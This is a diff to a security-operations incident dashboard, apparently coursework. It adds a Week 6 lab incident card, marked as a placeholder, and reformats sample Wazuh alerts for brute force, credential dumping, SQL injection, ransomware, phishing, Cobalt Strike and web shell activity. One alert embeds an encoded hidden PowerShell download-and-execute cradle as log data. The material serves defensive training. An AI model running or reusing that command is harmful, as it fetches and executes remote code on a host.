@@ -275,6 +275,21 @@
           <dl id="drawer-meta" class="grid grid-cols-1 gap-x-6 gap-y-3 text-sm sm:grid-cols-2"></dl>
         </section>
 
+        <!-- Week 6 assignment case brief (rendered only for records that provide it) -->
+        <section id="case-brief-section" class="hidden rounded-xl border border-sky-500/30 bg-sky-500/5 p-4">
+          <div class="mb-3 flex flex-wrap items-center justify-between gap-2">
+            <h4 class="text-sm font-semibold text-white" data-i18n="caseBrief">Week 6 Incident Card</h4>
+            <span id="case-brief-source" class="rounded bg-sky-500/10 px-2 py-1 text-[11px] font-medium text-sky-200 ring-1 ring-sky-500/30"></span>
+          </div>
+          <dl id="case-brief-details" class="grid grid-cols-1 gap-x-6 gap-y-3 text-sm sm:grid-cols-2"></dl>
+          <div class="mt-3 rounded-lg border border-slate-700 bg-slate-950/60 p-3">
+            <p class="text-xs font-semibold uppercase tracking-wider text-slate-400" data-i18n="caseEvidence">Evidence and assessment</p>
+            <ul id="case-brief-evidence" class="mt-2 list-disc space-y-1 pl-5 text-[13px] leading-relaxed text-slate-300"></ul>
+            <p id="case-brief-assessment" class="mt-3 text-[13px] leading-relaxed text-amber-200"></p>
+          </div>
+          <div id="case-brief-response" class="mt-3 grid grid-cols-1 gap-2 text-[13px] leading-relaxed md:grid-cols-3"></div>
+        </section>
+
         <!-- Playbook -->
         <section class="rounded-xl border border-slate-800 bg-slate-900 p-4">
           <div class="mb-3 flex flex-wrap items-center justify-between gap-2">
@@ -331,6 +346,65 @@
   <script id="embedded-incidents" type="application/json">
 [
   {
+    "id": "INC-W6-001",
+    "timestamp": "2026-12-01T00:15:00.000Z",
+    "title": "Week 6 lab: monitored test file change (pending real Wazuh evidence)",
+    "severity": "Medium",
+    "status": "Investigating",
+    "category": "file_integrity",
+    "mitre": {
+      "tactic": "N/A - authorised lab change",
+      "id": "N/A",
+      "name": "File Integrity Monitoring"
+    },
+    "rule_id": "PENDING-WAZUH",
+    "src_ip": "N/A (local file change)",
+    "dst_ip": "N/A",
+    "asset": {
+      "hostname": "g1-s1-victim",
+      "ip": "192.168.59.130",
+      "os": "Ubuntu 26.04 lab VM"
+    },
+    "case_brief": {
+      "source": "Practice case / Wazuh Manager API unavailable (no live alert yet)",
+      "affected_path": "/lab-fim/weekly6-test.txt",
+      "change": "Planned authorised lab action only: create or edit the test file in /lab-fim/. No system or production files changed.",
+      "alert_details": "Placeholder only. Replace with the actual Wazuh alert description (what changed, which agent reported it, and the rule message) after the Wazuh Manager API is available.",
+      "evidence": [
+        "The wazuh-agent service on g1-s1-victim is active, but the local Wazuh Manager API at 127.0.0.1:55000 is offline; no live alert was collected.",
+        "Authorised lab scope only: /lab-fim/weekly6-test.txt. No system files, real work files, accounts, network settings, or malware were used.",
+        "Submission checklist (replace placeholders): Wazuh alert screenshot, Incident Card screenshot, actual hostname/agent, event time, rule ID, and the observed file change."
+      ],
+      "assessment": "Insufficient evidence to confirm a real security incident. Treat as an authorised Week 6 lab/practice case and keep status Investigating until real Wazuh alert details are verified.",
+      "containment": "No containment action required for this authorised lab change. If an unexpected or unauthorised change is seen in real evidence, isolate the affected host/account and stop further changes.",
+      "recovery": "Restore weekly6-test.txt from backup or remove only that authorised test file after evidence is recorded. Do not alter unrelated files.",
+      "verification": "Verify the final state of /lab-fim/weekly6-test.txt, then confirm the real Wazuh alert fields (agent, timestamp, rule ID, path) match the recorded evidence."
+    },
+    "raw_log": {
+      "timestamp": "2026-12-01T00:15:00.000Z",
+      "rule": {
+        "level": 7,
+        "description": "Placeholder only - awaiting real Wazuh File Integrity Monitoring alert",
+        "id": "PENDING-WAZUH",
+        "groups": [
+          "syscheck",
+          "week6-lab",
+          "placeholder"
+        ]
+      },
+      "agent": {
+        "id": "PENDING",
+        "name": "g1-s1-victim",
+        "ip": "192.168.59.130"
+      },
+      "manager": {
+        "name": "wazuh-manager-unavailable"
+      },
+      "location": "/lab-fim/weekly6-test.txt",
+      "full_log": "No live Wazuh event has been received. The local Wazuh Manager API is unavailable. This is a practice placeholder; replace it with permitted real evidence."
+    }
+  },
+  {
     "id": "INC-1001",
     "timestamp": "2026-12-01T00:42:17.512Z",
     "title": "SSH brute force attack against bastion host",
@@ -338,29 +412,71 @@
     "status": "Resolved",
     "resolved_at": "2026-12-01T02:10:44.000Z",
     "category": "brute_force",
-    "mitre": { "tactic": "Credential Access", "id": "T1110.001", "name": "Brute Force: Password Guessing" },
+    "mitre": {
+      "tactic": "Credential Access",
+      "id": "T1110.001",
+      "name": "Brute Force: Password Guessing"
+    },
     "rule_id": "5712",
     "src_ip": "203.0.113.45",
     "dst_ip": "10.10.0.5",
-    "asset": { "hostname": "bastion-01", "ip": "10.10.0.5", "os": "Ubuntu 22.04 LTS" },
+    "asset": {
+      "hostname": "bastion-01",
+      "ip": "10.10.0.5",
+      "os": "Ubuntu 22.04 LTS"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T00:42:17.512Z",
       "rule": {
         "level": 10,
         "description": "sshd: brute force trying to get access to the system. Non existent user.",
         "id": "5712",
-        "mitre": { "id": ["T1110.001"], "tactic": ["Credential Access"], "technique": ["Password Guessing"] },
+        "mitre": {
+          "id": [
+            "T1110.001"
+          ],
+          "tactic": [
+            "Credential Access"
+          ],
+          "technique": [
+            "Password Guessing"
+          ]
+        },
         "frequency": 8,
         "firedtimes": 46,
-        "groups": ["syslog", "sshd", "authentication_failures"],
-        "pci_dss": ["11.4", "10.2.4", "10.2.5"],
-        "gdpr": ["IV_35.7.d", "IV_32.2"]
+        "groups": [
+          "syslog",
+          "sshd",
+          "authentication_failures"
+        ],
+        "pci_dss": [
+          "11.4",
+          "10.2.4",
+          "10.2.5"
+        ],
+        "gdpr": [
+          "IV_35.7.d",
+          "IV_32.2"
+        ]
       },
-      "agent": { "id": "003", "name": "bastion-01", "ip": "10.10.0.5" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "003",
+        "name": "bastion-01",
+        "ip": "10.10.0.5"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764549737.1182934",
-      "decoder": { "parent": "sshd", "name": "sshd" },
-      "data": { "srcip": "203.0.113.45", "srcport": "51422", "srcuser": "admin" },
+      "decoder": {
+        "parent": "sshd",
+        "name": "sshd"
+      },
+      "data": {
+        "srcip": "203.0.113.45",
+        "srcport": "51422",
+        "srcuser": "admin"
+      },
       "location": "/var/log/auth.log",
       "full_log": "Dec  1 00:42:17 bastion-01 sshd[22871]: Invalid user admin from 203.0.113.45 port 51422"
     }
@@ -372,29 +488,63 @@
     "severity": "Medium",
     "status": "Contained",
     "category": "brute_force",
-    "mitre": { "tactic": "Credential Access", "id": "T1110.003", "name": "Brute Force: Password Spraying" },
+    "mitre": {
+      "tactic": "Credential Access",
+      "id": "T1110.003",
+      "name": "Brute Force: Password Spraying"
+    },
     "rule_id": "60204",
     "src_ip": "198.51.100.23",
     "dst_ip": "10.20.3.14",
-    "asset": { "hostname": "fin-ws-014", "ip": "10.20.3.14", "os": "Windows 11 Enterprise" },
+    "asset": {
+      "hostname": "fin-ws-014",
+      "ip": "10.20.3.14",
+      "os": "Windows 11 Enterprise"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T01:15:03.221Z",
       "rule": {
         "level": 10,
         "description": "Multiple Windows logon failures",
         "id": "60204",
-        "mitre": { "id": ["T1110.003"], "tactic": ["Credential Access"], "technique": ["Password Spraying"] },
+        "mitre": {
+          "id": [
+            "T1110.003"
+          ],
+          "tactic": [
+            "Credential Access"
+          ],
+          "technique": [
+            "Password Spraying"
+          ]
+        },
         "frequency": 8,
         "firedtimes": 12,
-        "groups": ["windows", "windows_security", "authentication_failures"]
+        "groups": [
+          "windows",
+          "windows_security",
+          "authentication_failures"
+        ]
       },
-      "agent": { "id": "014", "name": "fin-ws-014", "ip": "10.20.3.14" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "014",
+        "name": "fin-ws-014",
+        "ip": "10.20.3.14"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764551703.2290011",
-      "decoder": { "name": "windows_eventchannel" },
+      "decoder": {
+        "name": "windows_eventchannel"
+      },
       "data": {
         "win": {
-          "system": { "eventID": "4625", "channel": "Security", "computer": "fin-ws-014.corp.local" },
+          "system": {
+            "eventID": "4625",
+            "channel": "Security",
+            "computer": "fin-ws-014.corp.local"
+          },
           "eventdata": {
             "targetUserName": "j.wilson",
             "logonType": "10",
@@ -415,28 +565,62 @@
     "severity": "Critical",
     "status": "Investigating",
     "category": "credential_access",
-    "mitre": { "tactic": "Credential Access", "id": "T1003.001", "name": "OS Credential Dumping: LSASS Memory" },
+    "mitre": {
+      "tactic": "Credential Access",
+      "id": "T1003.001",
+      "name": "OS Credential Dumping: LSASS Memory"
+    },
     "rule_id": "92900",
     "src_ip": "10.20.5.33",
     "dst_ip": "10.20.5.33",
-    "asset": { "hostname": "hr-ws-033", "ip": "10.20.5.33", "os": "Windows 10 Enterprise" },
+    "asset": {
+      "hostname": "hr-ws-033",
+      "ip": "10.20.5.33",
+      "os": "Windows 10 Enterprise"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T01:58:40.003Z",
       "rule": {
         "level": 15,
         "description": "Sysmon - Suspicious process accessed lsass.exe memory (possible credential dumping)",
         "id": "92900",
-        "mitre": { "id": ["T1003.001"], "tactic": ["Credential Access"], "technique": ["LSASS Memory"] },
+        "mitre": {
+          "id": [
+            "T1003.001"
+          ],
+          "tactic": [
+            "Credential Access"
+          ],
+          "technique": [
+            "LSASS Memory"
+          ]
+        },
         "firedtimes": 1,
-        "groups": ["windows", "sysmon", "sysmon_eid10_detections"]
+        "groups": [
+          "windows",
+          "sysmon",
+          "sysmon_eid10_detections"
+        ]
       },
-      "agent": { "id": "033", "name": "hr-ws-033", "ip": "10.20.5.33" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "033",
+        "name": "hr-ws-033",
+        "ip": "10.20.5.33"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764554320.3371820",
-      "decoder": { "name": "windows_eventchannel" },
+      "decoder": {
+        "name": "windows_eventchannel"
+      },
       "data": {
         "win": {
-          "system": { "eventID": "10", "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "hr-ws-033.corp.local" },
+          "system": {
+            "eventID": "10",
+            "channel": "Microsoft-Windows-Sysmon/Operational",
+            "computer": "hr-ws-033.corp.local"
+          },
           "eventdata": {
             "sourceImage": "C:\\Users\\Public\\Music\\mm64.exe",
             "targetImage": "C:\\Windows\\system32\\lsass.exe",
@@ -457,26 +641,61 @@
     "status": "Resolved",
     "resolved_at": "2026-12-01T03:45:20.000Z",
     "category": "web_attack",
-    "mitre": { "tactic": "Initial Access", "id": "T1190", "name": "Exploit Public-Facing Application" },
+    "mitre": {
+      "tactic": "Initial Access",
+      "id": "T1190",
+      "name": "Exploit Public-Facing Application"
+    },
     "rule_id": "31103",
     "src_ip": "192.0.2.77",
     "dst_ip": "10.10.1.21",
-    "asset": { "hostname": "web-prod-01", "ip": "10.10.1.21", "os": "Ubuntu 22.04 LTS / nginx 1.24" },
+    "asset": {
+      "hostname": "web-prod-01",
+      "ip": "10.10.1.21",
+      "os": "Ubuntu 22.04 LTS / nginx 1.24"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T02:30:11.874Z",
       "rule": {
         "level": 12,
         "description": "SQL injection attempt.",
         "id": "31103",
-        "mitre": { "id": ["T1190"], "tactic": ["Initial Access"], "technique": ["Exploit Public-Facing Application"] },
+        "mitre": {
+          "id": [
+            "T1190"
+          ],
+          "tactic": [
+            "Initial Access"
+          ],
+          "technique": [
+            "Exploit Public-Facing Application"
+          ]
+        },
         "firedtimes": 23,
-        "groups": ["web", "accesslog", "attack", "sql_injection"],
-        "pci_dss": ["6.5", "11.4", "6.5.1"]
+        "groups": [
+          "web",
+          "accesslog",
+          "attack",
+          "sql_injection"
+        ],
+        "pci_dss": [
+          "6.5",
+          "11.4",
+          "6.5.1"
+        ]
       },
-      "agent": { "id": "021", "name": "web-prod-01", "ip": "10.10.1.21" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "021",
+        "name": "web-prod-01",
+        "ip": "10.10.1.21"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764556211.4410093",
-      "decoder": { "name": "web-accesslog" },
+      "decoder": {
+        "name": "web-accesslog"
+      },
       "data": {
         "srcip": "192.0.2.77",
         "protocol": "GET",
@@ -494,28 +713,61 @@
     "severity": "High",
     "status": "Open",
     "category": "malware",
-    "mitre": { "tactic": "Execution", "id": "T1059.001", "name": "Command and Scripting Interpreter: PowerShell" },
+    "mitre": {
+      "tactic": "Execution",
+      "id": "T1059.001",
+      "name": "Command and Scripting Interpreter: PowerShell"
+    },
     "rule_id": "91816",
     "src_ip": "10.20.3.14",
     "dst_ip": "10.20.3.14",
-    "asset": { "hostname": "fin-ws-014", "ip": "10.20.3.14", "os": "Windows 11 Enterprise" },
+    "asset": {
+      "hostname": "fin-ws-014",
+      "ip": "10.20.3.14",
+      "os": "Windows 11 Enterprise"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T03:12:56.410Z",
       "rule": {
         "level": 12,
         "description": "Powershell executed an encoded command (-EncodedCommand)",
         "id": "91816",
-        "mitre": { "id": ["T1059.001"], "tactic": ["Execution"], "technique": ["PowerShell"] },
+        "mitre": {
+          "id": [
+            "T1059.001"
+          ],
+          "tactic": [
+            "Execution"
+          ],
+          "technique": [
+            "PowerShell"
+          ]
+        },
         "firedtimes": 2,
-        "groups": ["windows", "powershell"]
+        "groups": [
+          "windows",
+          "powershell"
+        ]
       },
-      "agent": { "id": "014", "name": "fin-ws-014", "ip": "10.20.3.14" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "014",
+        "name": "fin-ws-014",
+        "ip": "10.20.3.14"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764558776.5520481",
-      "decoder": { "name": "windows_eventchannel" },
+      "decoder": {
+        "name": "windows_eventchannel"
+      },
       "data": {
         "win": {
-          "system": { "eventID": "4104", "channel": "Microsoft-Windows-PowerShell/Operational", "computer": "fin-ws-014.corp.local" },
+          "system": {
+            "eventID": "4104",
+            "channel": "Microsoft-Windows-PowerShell/Operational",
+            "computer": "fin-ws-014.corp.local"
+          },
           "eventdata": {
             "scriptBlockText": "powershell.exe -nop -w hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
             "parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
@@ -534,25 +786,54 @@
     "status": "Resolved",
     "resolved_at": "2026-12-01T04:20:00.000Z",
     "category": "recon",
-    "mitre": { "tactic": "Discovery", "id": "T1046", "name": "Network Service Discovery" },
+    "mitre": {
+      "tactic": "Discovery",
+      "id": "T1046",
+      "name": "Network Service Discovery"
+    },
     "rule_id": "86601",
     "src_ip": "198.51.100.200",
     "dst_ip": "10.10.0.1",
-    "asset": { "hostname": "dmz-fw-01", "ip": "10.10.0.1", "os": "pfSense 2.7" },
+    "asset": {
+      "hostname": "dmz-fw-01",
+      "ip": "10.10.0.1",
+      "os": "pfSense 2.7"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T03:50:02.118Z",
       "rule": {
         "level": 3,
         "description": "Suricata: Alert - ET SCAN Possible Nmap User-Agent Observed",
         "id": "86601",
-        "mitre": { "id": ["T1046"], "tactic": ["Discovery"], "technique": ["Network Service Discovery"] },
+        "mitre": {
+          "id": [
+            "T1046"
+          ],
+          "tactic": [
+            "Discovery"
+          ],
+          "technique": [
+            "Network Service Discovery"
+          ]
+        },
         "firedtimes": 311,
-        "groups": ["ids", "suricata"]
+        "groups": [
+          "ids",
+          "suricata"
+        ]
       },
-      "agent": { "id": "001", "name": "dmz-fw-01", "ip": "10.10.0.1" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "001",
+        "name": "dmz-fw-01",
+        "ip": "10.10.0.1"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764561002.6630020",
-      "decoder": { "name": "json" },
+      "decoder": {
+        "name": "json"
+      },
       "data": {
         "event_type": "alert",
         "src_ip": "198.51.100.200",
@@ -560,7 +841,13 @@
         "dest_ip": "10.10.0.1",
         "dest_port": "443",
         "proto": "TCP",
-        "alert": { "action": "allowed", "signature_id": "2024364", "signature": "ET SCAN Possible Nmap User-Agent Observed", "category": "Web Application Attack", "severity": "1" }
+        "alert": {
+          "action": "allowed",
+          "signature_id": "2024364",
+          "signature": "ET SCAN Possible Nmap User-Agent Observed",
+          "category": "Web Application Attack",
+          "severity": "1"
+        }
       },
       "location": "/var/log/suricata/eve.json"
     }
@@ -572,27 +859,57 @@
     "severity": "Critical",
     "status": "Contained",
     "category": "ransomware",
-    "mitre": { "tactic": "Impact", "id": "T1486", "name": "Data Encrypted for Impact" },
+    "mitre": {
+      "tactic": "Impact",
+      "id": "T1486",
+      "name": "Data Encrypted for Impact"
+    },
     "rule_id": "100210",
     "src_ip": "10.20.5.33",
     "dst_ip": "10.30.0.12",
-    "asset": { "hostname": "fs-01", "ip": "10.30.0.12", "os": "Windows Server 2022" },
+    "asset": {
+      "hostname": "fs-01",
+      "ip": "10.30.0.12",
+      "os": "Windows Server 2022"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T04:25:37.660Z",
       "rule": {
         "level": 15,
         "description": "FIM: High rate of file modifications with ransomware extension (.lockbit) detected",
         "id": "100210",
-        "mitre": { "id": ["T1486"], "tactic": ["Impact"], "technique": ["Data Encrypted for Impact"] },
+        "mitre": {
+          "id": [
+            "T1486"
+          ],
+          "tactic": [
+            "Impact"
+          ],
+          "technique": [
+            "Data Encrypted for Impact"
+          ]
+        },
         "frequency": 200,
         "timeframe": 60,
         "firedtimes": 1,
-        "groups": ["syscheck", "ransomware", "custom"]
+        "groups": [
+          "syscheck",
+          "ransomware",
+          "custom"
+        ]
       },
-      "agent": { "id": "112", "name": "fs-01", "ip": "10.30.0.12" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "112",
+        "name": "fs-01",
+        "ip": "10.30.0.12"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764563137.7740112",
-      "decoder": { "name": "syscheck_new_entry" },
+      "decoder": {
+        "name": "syscheck_new_entry"
+      },
       "syscheck": {
         "path": "D:\\Shares\\Finance\\Q4_Budget_2026.xlsx.lockbit",
         "event": "added",
@@ -612,30 +929,69 @@
     "status": "Resolved",
     "resolved_at": "2026-12-01T06:00:12.000Z",
     "category": "phishing",
-    "mitre": { "tactic": "Initial Access", "id": "T1566.001", "name": "Phishing: Spearphishing Attachment" },
+    "mitre": {
+      "tactic": "Initial Access",
+      "id": "T1566.001",
+      "name": "Phishing: Spearphishing Attachment"
+    },
     "rule_id": "100320",
     "src_ip": "203.0.113.88",
     "dst_ip": "10.30.0.25",
-    "asset": { "hostname": "exch-01", "ip": "10.30.0.25", "os": "Exchange Server 2019" },
+    "asset": {
+      "hostname": "exch-01",
+      "ip": "10.30.0.25",
+      "os": "Exchange Server 2019"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T05:05:19.302Z",
       "rule": {
         "level": 9,
         "description": "Mail gateway: message with suspicious attachment type (.iso) delivered to inbox",
         "id": "100320",
-        "mitre": { "id": ["T1566.001"], "tactic": ["Initial Access"], "technique": ["Spearphishing Attachment"] },
+        "mitre": {
+          "id": [
+            "T1566.001"
+          ],
+          "tactic": [
+            "Initial Access"
+          ],
+          "technique": [
+            "Spearphishing Attachment"
+          ]
+        },
         "firedtimes": 4,
-        "groups": ["mail", "phishing", "custom"]
+        "groups": [
+          "mail",
+          "phishing",
+          "custom"
+        ]
       },
-      "agent": { "id": "025", "name": "exch-01", "ip": "10.30.0.25" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "025",
+        "name": "exch-01",
+        "ip": "10.30.0.25"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764565519.8850334",
-      "decoder": { "name": "json" },
+      "decoder": {
+        "name": "json"
+      },
       "data": {
         "sender": "billing@invoice-secure-update.example",
-        "recipients": ["s.somchai@corp.local", "a.kanya@corp.local", "m.lee@corp.local", "finance@corp.local"],
+        "recipients": [
+          "s.somchai@corp.local",
+          "a.kanya@corp.local",
+          "m.lee@corp.local",
+          "finance@corp.local"
+        ],
         "subject": "Overdue Invoice #INV-88421 – action required",
-        "attachment": { "name": "INV-88421.iso", "sha256": "4b1e0c9d8a7f6e5d4c3b2a1908f7e6d5c4b3a2918f7e6d5c4b3a2918f7e6d5c4", "size": 1458176 },
+        "attachment": {
+          "name": "INV-88421.iso",
+          "sha256": "4b1e0c9d8a7f6e5d4c3b2a1908f7e6d5c4b3a2918f7e6d5c4b3a2918f7e6d5c4",
+          "size": 1458176
+        },
         "spf": "softfail",
         "dkim": "none",
         "action": "delivered"
@@ -650,25 +1006,54 @@
     "severity": "Critical",
     "status": "Investigating",
     "category": "c2",
-    "mitre": { "tactic": "Command and Control", "id": "T1071.001", "name": "Application Layer Protocol: Web Protocols" },
+    "mitre": {
+      "tactic": "Command and Control",
+      "id": "T1071.001",
+      "name": "Application Layer Protocol: Web Protocols"
+    },
     "rule_id": "86601",
     "src_ip": "10.20.5.33",
     "dst_ip": "192.0.2.150",
-    "asset": { "hostname": "hr-ws-033", "ip": "10.20.5.33", "os": "Windows 10 Enterprise" },
+    "asset": {
+      "hostname": "hr-ws-033",
+      "ip": "10.20.5.33",
+      "os": "Windows 10 Enterprise"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T05:48:44.950Z",
       "rule": {
         "level": 14,
         "description": "Suricata: Alert - ET MALWARE Cobalt Strike Beacon Observed",
         "id": "86601",
-        "mitre": { "id": ["T1071.001"], "tactic": ["Command and Control"], "technique": ["Web Protocols"] },
+        "mitre": {
+          "id": [
+            "T1071.001"
+          ],
+          "tactic": [
+            "Command and Control"
+          ],
+          "technique": [
+            "Web Protocols"
+          ]
+        },
         "firedtimes": 57,
-        "groups": ["ids", "suricata"]
+        "groups": [
+          "ids",
+          "suricata"
+        ]
       },
-      "agent": { "id": "001", "name": "dmz-fw-01", "ip": "10.10.0.1" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "001",
+        "name": "dmz-fw-01",
+        "ip": "10.10.0.1"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764568124.9960871",
-      "decoder": { "name": "json" },
+      "decoder": {
+        "name": "json"
+      },
       "data": {
         "event_type": "alert",
         "src_ip": "10.20.5.33",
@@ -676,8 +1061,18 @@
         "dest_ip": "192.0.2.150",
         "dest_port": "443",
         "proto": "TCP",
-        "http": { "hostname": "cdn-static-assets.example", "url": "/jquery-3.3.1.min.js", "http_user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; Trident/7.0; rv:11.0) like Gecko" },
-        "alert": { "action": "allowed", "signature_id": "2027082", "signature": "ET MALWARE Cobalt Strike Beacon Observed", "category": "A Network Trojan was detected", "severity": "1" }
+        "http": {
+          "hostname": "cdn-static-assets.example",
+          "url": "/jquery-3.3.1.min.js",
+          "http_user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; Trident/7.0; rv:11.0) like Gecko"
+        },
+        "alert": {
+          "action": "allowed",
+          "signature_id": "2027082",
+          "signature": "ET MALWARE Cobalt Strike Beacon Observed",
+          "category": "A Network Trojan was detected",
+          "severity": "1"
+        }
       },
       "location": "/var/log/suricata/eve.json"
     }
@@ -689,29 +1084,68 @@
     "severity": "High",
     "status": "Open",
     "category": "privilege_escalation",
-    "mitre": { "tactic": "Persistence", "id": "T1136.001", "name": "Create Account: Local Account" },
+    "mitre": {
+      "tactic": "Persistence",
+      "id": "T1136.001",
+      "name": "Create Account: Local Account"
+    },
     "rule_id": "60109",
     "src_ip": "10.20.5.33",
     "dst_ip": "10.30.0.42",
-    "asset": { "hostname": "app-srv-02", "ip": "10.30.0.42", "os": "Windows Server 2019" },
+    "asset": {
+      "hostname": "app-srv-02",
+      "ip": "10.30.0.42",
+      "os": "Windows Server 2019"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T06:30:08.147Z",
       "rule": {
         "level": 8,
         "description": "User account enabled or created",
         "id": "60109",
-        "mitre": { "id": ["T1136.001"], "tactic": ["Persistence"], "technique": ["Local Account"] },
+        "mitre": {
+          "id": [
+            "T1136.001"
+          ],
+          "tactic": [
+            "Persistence"
+          ],
+          "technique": [
+            "Local Account"
+          ]
+        },
         "firedtimes": 1,
-        "groups": ["windows", "windows_security", "adduser", "account_changed"]
+        "groups": [
+          "windows",
+          "windows_security",
+          "adduser",
+          "account_changed"
+        ]
       },
-      "agent": { "id": "042", "name": "app-srv-02", "ip": "10.30.0.42" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "042",
+        "name": "app-srv-02",
+        "ip": "10.30.0.42"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764570608.1071234",
-      "decoder": { "name": "windows_eventchannel" },
+      "decoder": {
+        "name": "windows_eventchannel"
+      },
       "data": {
         "win": {
-          "system": { "eventID": "4720", "channel": "Security", "computer": "app-srv-02.corp.local" },
-          "eventdata": { "targetUserName": "svc_backup2", "subjectUserName": "p.narong", "subjectDomainName": "CORP" }
+          "system": {
+            "eventID": "4720",
+            "channel": "Security",
+            "computer": "app-srv-02.corp.local"
+          },
+          "eventdata": {
+            "targetUserName": "svc_backup2",
+            "subjectUserName": "p.narong",
+            "subjectDomainName": "CORP"
+          }
         }
       },
       "location": "EventChannel"
@@ -724,25 +1158,56 @@
     "severity": "Critical",
     "status": "Contained",
     "category": "web_attack",
-    "mitre": { "tactic": "Persistence", "id": "T1505.003", "name": "Server Software Component: Web Shell" },
+    "mitre": {
+      "tactic": "Persistence",
+      "id": "T1505.003",
+      "name": "Server Software Component: Web Shell"
+    },
     "rule_id": "554",
     "src_ip": "192.0.2.77",
     "dst_ip": "10.10.1.22",
-    "asset": { "hostname": "web-prod-02", "ip": "10.10.1.22", "os": "Ubuntu 22.04 LTS / Apache 2.4" },
+    "asset": {
+      "hostname": "web-prod-02",
+      "ip": "10.10.1.22",
+      "os": "Ubuntu 22.04 LTS / Apache 2.4"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T07:10:25.531Z",
       "rule": {
         "level": 12,
         "description": "File added to the system (PHP file in web uploads directory)",
         "id": "554",
-        "mitre": { "id": ["T1505.003"], "tactic": ["Persistence"], "technique": ["Web Shell"] },
+        "mitre": {
+          "id": [
+            "T1505.003"
+          ],
+          "tactic": [
+            "Persistence"
+          ],
+          "technique": [
+            "Web Shell"
+          ]
+        },
         "firedtimes": 1,
-        "groups": ["ossec", "syscheck", "syscheck_entry_added", "syscheck_file"]
+        "groups": [
+          "ossec",
+          "syscheck",
+          "syscheck_entry_added",
+          "syscheck_file"
+        ]
       },
-      "agent": { "id": "022", "name": "web-prod-02", "ip": "10.10.1.22" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "022",
+        "name": "web-prod-02",
+        "ip": "10.10.1.22"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764573025.1182290",
-      "decoder": { "name": "syscheck_new_entry" },
+      "decoder": {
+        "name": "syscheck_new_entry"
+      },
       "syscheck": {
         "path": "/var/www/html/uploads/avatar_7731.php",
         "event": "added",
@@ -763,29 +1228,72 @@
     "severity": "High",
     "status": "Investigating",
     "category": "lateral_movement",
-    "mitre": { "tactic": "Lateral Movement", "id": "T1021.002", "name": "Remote Services: SMB/Windows Admin Shares" },
+    "mitre": {
+      "tactic": "Lateral Movement",
+      "id": "T1021.002",
+      "name": "Remote Services: SMB/Windows Admin Shares"
+    },
     "rule_id": "61138",
     "src_ip": "10.20.5.33",
     "dst_ip": "10.30.0.10",
-    "asset": { "hostname": "dc-01", "ip": "10.30.0.10", "os": "Windows Server 2022 (AD DS)" },
+    "asset": {
+      "hostname": "dc-01",
+      "ip": "10.30.0.10",
+      "os": "Windows Server 2022 (AD DS)"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T08:02:49.006Z",
       "rule": {
         "level": 12,
         "description": "New Windows service created: PSEXESVC (possible PsExec lateral movement)",
         "id": "61138",
-        "mitre": { "id": ["T1021.002", "T1569.002"], "tactic": ["Lateral Movement", "Execution"], "technique": ["SMB/Windows Admin Shares", "Service Execution"] },
+        "mitre": {
+          "id": [
+            "T1021.002",
+            "T1569.002"
+          ],
+          "tactic": [
+            "Lateral Movement",
+            "Execution"
+          ],
+          "technique": [
+            "SMB/Windows Admin Shares",
+            "Service Execution"
+          ]
+        },
         "firedtimes": 3,
-        "groups": ["windows", "windows_system", "service_installed"]
+        "groups": [
+          "windows",
+          "windows_system",
+          "service_installed"
+        ]
       },
-      "agent": { "id": "010", "name": "dc-01", "ip": "10.30.0.10" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "010",
+        "name": "dc-01",
+        "ip": "10.30.0.10"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764576169.1293001",
-      "decoder": { "name": "windows_eventchannel" },
+      "decoder": {
+        "name": "windows_eventchannel"
+      },
       "data": {
         "win": {
-          "system": { "eventID": "7045", "channel": "System", "computer": "dc-01.corp.local" },
